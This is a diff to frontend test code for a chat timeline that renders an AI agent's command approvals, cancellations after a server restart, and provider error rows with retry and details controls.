-  await expect
-    .element(screen.getByRole("group", { name: "Command approval" }))
-    .not.toBeInTheDocument();
-  await vi.waitFor(() => expect(screen.text()).not.toContain("Waiting for approval"));
+  await vi.waitFor(() => expect(screen.text()).not.toContain("Declined"));
   await screen.getByRole("button", { expanded: false }).click();
-  await expect
-    .element(screen.getByRole("button", { name: approvals[0]!.detail!, exact: true }))
-    .toBeVisible();
-  await expect.element(screen.getByText("Open the current tab", { exact: true })).toBeVisible();
+  await expect.element(screen.getByText("Approved \u00b7 git push origin main")).toBeVisible();
+});
+
+it("names the command a server restart left without an answer", async () => {
+  setup();
+  const runId = RunId.make("cut-short-run");
+  const threadId = ThreadId.make("cut-short-thread");
+  const requestId = RuntimeRequestId.make("cut-short-request");
+  const at = (second: number) => DateTime.makeUnsafe(`2026-09-20T12:00:0${second}.000Z`);
+  const row = (id: string, ordinal: number, fields: Record<string, unknown>) =>
+    ({
+      position: ordinal,
+      visibility: "local",
+      sourceThreadId: threadId,
+      sourceItemId: TurnItemId.make(id),
+      item: {
+        id: TurnItemId.make(id),
+        threadId,
+        runId,
+        nodeId: null,
+        providerThreadId: null,
+        providerTurnId: null,
+        nativeItemRef: null,
+        parentItemId: null,
+        ordinal,
+        status: "completed",
+        title: null,
+        startedAt: at(ordinal),
+        completedAt: at(ordinal),
+        updatedAt: at(ordinal),
+        ...fields,
+      },
+    }) as never;
+  const timelineEntries = deriveTimelineEntriesFromVisibleTurnItems({
+    visibleTurnItems: [
+      row("cut-short-prompt", 0, {
+        type: "user_message",
+        messageId: MessageId.make("cut-short-prompt"),
+        createdBy: "user",
+        creationSource: "web",
+        inputIntent: "turn_start",
+        text: "Migrate staging",
+        attachments: [],
+      }),
+      row("cut-short-step", 1, { type: "command_execution", input: "pwd", output: "/srv" }),
+      row("cut-short-approval", 2, {
+        type: "approval_request",
+        status: "cancelled",
+        requestId,
+        requestKind: "command",
+        prompt: "npm run migrate",
+      }),
+      row("cut-short-notice", 3, {
+        type: "system_notice",
+        title: "Server restarted",
+        message: "Cancelled because the server restarted before the provider work completed.",
+      }),
+    ],
+    runtimeRequests: [
+      {
+        id: requestId,
+        nodeId: NodeId.make("cut-short-node"),
+        providerTurnId: null,
+        nativeRequestRef: null,
+        kind: "command",
+        status: "expired",
+        responseCapability: { type: "not_resumable", reason: "The server restarted." },
+        createdAt: at(2),
+        resolvedAt: at(3),
+      },
+    ],
+    optimisticMessages: [],
+  });
+  await using screen = await renderElement(
+    <MessagesTimeline
+      {...baseProps()}
+      timelineEntries={timelineEntries}
+      latestRun={{
+        runId,
+        status: "cancelled",
+        startedAt: DateTime.formatIso(at(0)),
+        completedAt: DateTime.formatIso(at(3)),
+      }}
+      isWorking={false}
+    />,
+  );
+  await expect.element(screen.getByText("Not carried out \u00b7 npm run migrate")).toBeVisible();
+  // The step before it folds away with the turn.
+  expect(screen.container.querySelector('[data-work-entry-id="cut-short-step"]')).toBeNull();
 });
 
 it("renders lone in-progress tools on settled failed turns in WorkGroupSection", async () => {
@@ -2312,10 +2578,13 @@ it("renders lone in-progress tools on settled failed turns in WorkGroupSection",
   });
 
   const props = baseProps();
+  const onRetryRun = vi.fn();
   await using screen = await renderElement(
     <MessagesTimeline
       {...props}
       timelineEntries={foldedEntries}
+      retryableRunId={foldedRunId}
+      onRetryRun={onRetryRun}
       latestRun={{
         runId: foldedRunId,
         status: "failed",
@@ -2325,7 +2594,20 @@ it("renders lone in-progress tools on settled failed turns in WorkGroupSection",
       isWorking={false}
     />,
   );
+  await expect.element(screen.getByText("The provider returned an error")).toBeVisible();
+  // The provider's own reason is in the row; only one that two lines cannot hold opens.
   await expect.element(screen.getByText("The provider stopped this turn.")).toBeVisible();
+  expect(screen.buttons(/^Details/)).toHaveLength(0);
+  const middle = (element: Element) => {
+    const { top, bottom } = element.getBoundingClientRect();
+    return (top + bottom) / 2;
+  };
+  const failure = screen.container.querySelector('[data-v2-item-type="error"]')!;
+  const failedAt = failure.querySelector(".tabular-nums")!;
+  const title = screen.getByText("The provider returned an error").element();
+  expect(Math.abs(middle(failedAt) - middle(title))).toBeLessThan(3);
+  await click(screen.button(/^Retry/));
+  expect(onRetryRun).toHaveBeenCalledWith(foldedRunId);
   expect(screen.container.querySelector('[data-work-entry-id="cmd-before-error"]')).toBeNull();
 
   await click(screen.button(/^Worked/));
@@ -2372,7 +2654,7 @@ it("renders lone in-progress tools on settled failed turns in WorkGroupSection",
         status: "failed",
         failure: {
           class: "provider_error",
-          message: "The provider stopped this turn.",
+          message: "The provider stopped this turn. ".repeat(40),
           code: null,
           retryable: true,
         },
@@ -2400,4 +2682,11 @@ it("renders lone in-progress tools on settled failed turns in WorkGroupSection",
     expect(row).not.toBeNull();
     expect(row?.textContent).toContain("git status");
   });
+  const reason = screen.getByText(/^(The provider stopped this turn\. ){2}/).element();
+  const collapsedHeight = reason.clientHeight;
+  expect(reason.scrollHeight).toBeGreaterThan(collapsedHeight);
+  await click(screen.button(/^Details/));
+  await vi.waitFor(() => expect(reason.clientHeight).toBe(reason.scrollHeight));
+  await click(screen.button(/^Details/));
+  await vi.waitFor(() => expect(reason.clientHeight).toBe(collapsedHeight));
 });
